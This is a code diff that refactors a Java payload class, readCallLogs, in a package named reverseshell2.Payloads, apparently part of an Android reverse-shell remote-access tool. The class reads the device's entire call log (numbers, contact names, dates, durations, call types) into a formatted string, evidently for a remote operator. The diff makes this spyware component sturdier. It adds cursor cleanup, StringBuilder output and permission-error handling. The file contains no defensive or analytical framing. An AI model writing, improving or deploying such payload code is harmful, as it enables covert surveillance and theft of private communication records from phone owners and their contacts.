@@ -1,52 +1,51 @@
 package com.example.reverseshell2.Payloads;
 
-import android.app.Activity;
 import android.content.Context;
 import android.database.Cursor;
-import android.net.Uri;
 import android.provider.CallLog;
 
 import java.util.Date;
 
 public class readCallLogs {
 
-    Context context;
-    Activity activity;
+    private final Context context;
 
-    String call_logs;
-
-    public readCallLogs(Context context,Activity activity) {
+    public readCallLogs(Context context) {
         this.context = context;
-        this.activity = activity;
     }
 
-
-    public String readLogs(){
-        Uri allCalls = Uri.parse("content://call_log/calls");
-        Cursor c = activity.managedQuery(allCalls, null, null, null, null);
-
-        try{
-            if (c.moveToFirst()) {
+    public String readLogs() {
+        StringBuilder call_logs = new StringBuilder();
+        Cursor c = null;
+        try {
+            c = context.getContentResolver().query(CallLog.Calls.CONTENT_URI, null, null, null, null);
+            if (c != null && c.moveToFirst()) {
                 for (int i = 0; i < c.getCount(); ++i) {
-                    String iterator = String.valueOf(i);
-                    String num= c.getString(c.getColumnIndexOrThrow(CallLog.Calls.NUMBER));
-                    String name= c.getString(c.getColumnIndexOrThrow(CallLog.Calls.CACHED_NAME));
+                    String num = c.getString(c.getColumnIndexOrThrow(CallLog.Calls.NUMBER));
+                    String name = c.getString(c.getColumnIndexOrThrow(CallLog.Calls.CACHED_NAME));
                     String duration = c.getString(c.getColumnIndexOrThrow(CallLog.Calls.DURATION));
                     int type = Integer.parseInt(c.getString(c.getColumnIndexOrThrow(CallLog.Calls.TYPE)));
                     String callDate = c.getString(c.getColumnIndexOrThrow(CallLog.Calls.DATE));
-                    Date callDayTime = new Date(Long.valueOf(callDate));
-                    String fi = "#"+iterator+"\n"+"Number : "+num+"\n"+"Name : "+name+"\n"+"Date : "+callDayTime+"\n"+"Duration : "+duration+"\n"
-                            +"Type : "+type+"\n";
-
-                    call_logs+=fi+"\n";
+                    Date callDayTime = new Date(Long.parseLong(callDate));
+                    call_logs.append("#").append(i).append("\n")
+                            .append("Number : ").append(num).append("\n")
+                            .append("Name : ").append(name).append("\n")
+                            .append("Date : ").append(callDayTime).append("\n")
+                            .append("Duration : ").append(duration).append("\n")
+                            .append("Type : ").append(type).append("\n\n");
                     c.moveToNext();
                 }
-                call_logs += "\n";
+                call_logs.append("\n");
             }
-        }catch (NullPointerException e){
-            call_logs=" ";
+        } catch (SecurityException e) {
+            return "Permission denied: " + e.getMessage();
+        } catch (Exception e) {
+            return "Unable to read call logs: " + e.getMessage();
+        } finally {
+            if (c != null) {
+                c.close();
+            }
         }
-            return call_logs;
+        return call_logs.length() == 0 ? null : call_logs.toString();
     }
-
 }
